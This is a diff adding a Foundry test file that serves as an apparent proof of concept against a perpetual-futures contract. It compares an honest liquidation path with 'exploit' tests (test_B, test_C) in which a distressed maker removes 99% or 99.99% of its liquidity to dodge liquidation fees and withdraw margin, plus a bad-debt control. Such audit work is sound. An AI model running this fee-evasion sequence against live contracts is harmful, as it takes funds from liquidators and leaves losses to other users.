@@ -1,0 +1,199 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../UnitBase.sol";
+import {Perp} from "../../src/Perp.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Errors.sol";
+import "../../src/libraries/Structs.sol";
+import {console2} from "forge-std/console2.sol";
+
+// Scale everything 100x so MIN_OPENING_MARGIN (5 USDC) is not the binding constraint
+// and the health check is what actually gates withdrawals.
+contract PartialMakerHeadToHead is Base {
+    using SafeTransferLib for address;
+
+    Perp public perp;
+    uint256 public m1;
+    uint256 public m2;
+
+    uint128 constant BIG_M1_MARGIN = 10_000e6;
+    uint128 constant BIG_M1_LIQ = 33_500_000_000;
+    uint128 constant BIG_M2_MARGIN = 10_000e6;
+    uint128 constant BIG_M2_LIQ = 7_000_000_000;
+    uint128 constant BIG_T1_MARGIN = 1_000e6;
+    int256 constant BIG_T1_DELTA = 40e6;
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+        deal(USDC, MAKER_1_OPENER, BIG_M1_MARGIN);
+        vm.startPrank(MAKER_1_OPENER);
+        USDC.safeApprove(address(perp), BIG_M1_MARGIN);
+        m1 = perp.openMaker(
+            OpenMakerParams({
+                holder: MAKER_1_HOLDER,
+                margin: BIG_M1_MARGIN,
+                tickLower: MAKER_1_TICK_LOWER,
+                tickUpper: MAKER_1_TICK_UPPER,
+                liquidity: BIG_M1_LIQ,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        vm.stopPrank();
+
+        deal(USDC, MAKER_2_OPENER, BIG_M2_MARGIN);
+        vm.startPrank(MAKER_2_OPENER);
+        USDC.safeApprove(address(perp), BIG_M2_MARGIN);
+        m2 = perp.openMaker(
+            OpenMakerParams({
+                holder: MAKER_2_HOLDER,
+                margin: BIG_M2_MARGIN,
+                tickLower: MAKER_2_TICK_LOWER,
+                tickUpper: MAKER_2_TICK_UPPER,
+                liquidity: BIG_M2_LIQ,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        vm.stopPrank();
+    }
+
+    function _stress() internal {
+        deal(USDC, TAKER_1_OPENER, BIG_T1_MARGIN);
+        vm.startPrank(TAKER_1_OPENER);
+        USDC.safeApprove(address(perp), BIG_T1_MARGIN);
+        perp.openTaker(
+            OpenTakerParams({
+                holder: TAKER_1_HOLDER,
+                margin: BIG_T1_MARGIN,
+                perpDelta: BIG_T1_DELTA,
+                amt1Limit: MAX_AMT1_IN
+            })
+        );
+        vm.stopPrank();
+        updateBeacon(INITIAL_INDEX * 3 / 2);
+        perp.touch();
+        skip(1 hours);
+        perp.touch();
+        skip(1 weeks);
+        perp.touch();
+    }
+
+    function _maxMakerWithdraw() internal returns (uint128) {
+        uint128 hi = position(perp, m1).margin;
+        uint128 lo = 0;
+        while (lo < hi) {
+            uint128 mid = (lo + hi + 1) / 2;
+            uint256 sn = vm.snapshotState();
+            AdjustMakerParams memory ap = AdjustMakerParams({
+                posId: m1,
+                liquidityDelta: 0,
+                marginDelta: -int128(mid),
+                amt0Limit: 0,
+                amt1Limit: 0
+            });
+            vm.prank(MAKER_1_HOLDER);
+            (bool ok,) = address(perp).call(abi.encodeWithSelector(perp.adjustMaker.selector, ap));
+            vm.revertToState(sn);
+            if (ok) lo = mid;
+            else hi = mid - 1;
+        }
+        return lo;
+    }
+
+    function _maxTakerWithdraw() internal returns (uint128) {
+        uint128 hi = position(perp, m1).margin;
+        uint128 lo = 0;
+        while (lo < hi) {
+            uint128 mid = (lo + hi + 1) / 2;
+            uint256 sn = vm.snapshotState();
+            AdjustTakerParams memory ap =
+                AdjustTakerParams({posId: m1, marginDelta: -int128(mid), perpDelta: 0, amt1Limit: MAX_AMT1_IN});
+            vm.prank(MAKER_1_HOLDER);
+            (bool ok,) = address(perp).call(abi.encodeWithSelector(perp.adjustTaker.selector, ap));
+            vm.revertToState(sn);
+            if (ok) lo = mid;
+            else hi = mid - 1;
+        }
+        return lo;
+    }
+
+    // HONEST PATH: full liquidation -> converts to taker -> withdraw as much as allowed
+    function test_A_honest() public {
+        _stress();
+        uint128 fullL = makerDetails(perp, m1).liquidity;
+        vm.prank(LIQUIDATOR);
+        perp.liquidateMaker(m1, LIQUIDATION_FEE_RECIPIENT, fullL);
+        Position memory p = position(perp, m1);
+        console2.log("[HONEST] margin after full liq", p.margin);
+        console2.log("[HONEST] residual delta0", p.delta.amount0());
+        console2.log("[HONEST] residual delta1", p.delta.amount1());
+        console2.log("[HONEST] max withdrawable", _maxTakerWithdraw());
+        console2.log("[HONEST] liq fee paid to 3rd party", USDC.balanceOf(LIQUIDATION_FEE_RECIPIENT));
+    }
+
+    // EXPLOIT PATH: owner self-removes 99% of liquidity (zero fee), then withdraws
+    function test_B_exploit() public {
+        _stress();
+        uint128 fullL = makerDetails(perp, m1).liquidity;
+        AdjustMakerParams memory ap = AdjustMakerParams({
+            posId: m1,
+            liquidityDelta: -int128(uint128(uint256(fullL) * 99 / 100)),
+            marginDelta: 0,
+            amt0Limit: 0,
+            amt1Limit: 0
+        });
+        vm.prank(MAKER_1_HOLDER);
+        perp.adjustMaker(ap);
+        Position memory p = position(perp, m1);
+        console2.log("[EXPLOIT] margin after rescue", p.margin);
+        console2.log("[EXPLOIT] residual delta0", p.delta.amount0());
+        console2.log("[EXPLOIT] residual delta1", p.delta.amount1());
+        console2.log("[EXPLOIT] dust liquidity", makerDetails(perp, m1).liquidity);
+        console2.log("[EXPLOIT] max withdrawable", _maxMakerWithdraw());
+        console2.log("[EXPLOIT] liq fee paid: 0");
+    }
+
+    // Same, but 99.99% removal for maximum ratio inflation
+    function test_C_exploit_9999() public {
+        _stress();
+        uint128 fullL = makerDetails(perp, m1).liquidity;
+        AdjustMakerParams memory ap = AdjustMakerParams({
+            posId: m1,
+            liquidityDelta: -int128(uint128(uint256(fullL) * 9999 / 10000)),
+            marginDelta: 0,
+            amt0Limit: 0,
+            amt1Limit: 0
+        });
+        vm.prank(MAKER_1_HOLDER);
+        perp.adjustMaker(ap);
+        console2.log("[EXPLOIT99.99] margin", position(perp, m1).margin);
+        console2.log("[EXPLOIT99.99] delta0", position(perp, m1).delta.amount0());
+        console2.log("[EXPLOIT99.99] delta1", position(perp, m1).delta.amount1());
+        console2.log("[EXPLOIT99.99] max withdrawable", _maxMakerWithdraw());
+    }
+
+    // Control for the bad-debt figure: does the 4x move create bad debt even WITHOUT any rescue?
+    function test_D_badDebtControl_noRescue() public {
+        _stress();
+        updateBeacon(INITIAL_INDEX * 4);
+        perp.touch();
+        skip(1 hours);
+        perp.touch();
+        skip(8 weeks);
+        perp.touch();
+        uint128 rem = makerDetails(perp, m1).liquidity;
+        vm.prank(LIQUIDATOR);
+        (bool ok,) =
+            address(perp).call(abi.encodeWithSelector(perp.liquidateMaker.selector, m1, LIQUIDATION_FEE_RECIPIENT, rem));
+        console2.log("[CONTROL] full liq ok?", ok);
+        console2.log("[CONTROL] badDebt", perp.solvencyState().badDebt);
+        console2.log("[CONTROL] totalMargin", perp.solvencyState().totalMargin);
+        console2.log("[CONTROL] real USDC", USDC.balanceOf(address(perp)));
+    }
+}
